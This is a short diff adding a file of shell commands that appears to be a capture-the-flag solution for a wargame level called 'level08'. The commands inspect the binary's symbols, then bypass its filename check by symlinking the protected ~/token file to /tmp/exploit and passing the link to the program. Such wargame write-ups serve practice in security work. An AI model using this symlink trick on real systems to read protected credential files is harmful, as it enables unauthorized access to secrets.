@@ -1,0 +1,7 @@
+nm -u level08
+
+./level08 token
+
+ln -s ~/token /tmp/exploit
+
+./level08 /tmp/exploit
